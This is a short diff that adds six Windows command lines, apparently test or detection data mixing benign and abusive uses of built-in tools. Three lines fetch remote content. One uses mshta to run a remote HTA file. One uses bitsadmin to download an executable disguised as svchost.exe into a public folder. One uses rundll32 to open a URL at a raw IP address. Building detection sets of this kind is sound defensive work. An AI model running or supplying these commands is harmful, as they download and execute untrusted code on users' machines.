@@ -1,0 +1,6 @@
+certutil.exe -hashfile C:\Users\ahmed\report.pdf SHA256
+mshta.exe http://cdn-files-sync.net/update.hta
+bitsadmin.exe /transfer job1 /download /priority normal http://files-dl.sync-node.net/svchost.exe C:\Users\Public\s.exe
+regsvr32.exe C:\Windows\System32\comdlg32.dll
+rundll32.exe url.dll,OpenURL http://185.220.101.4/help.html
+certutil.exe -verifyctl AuthRootWU
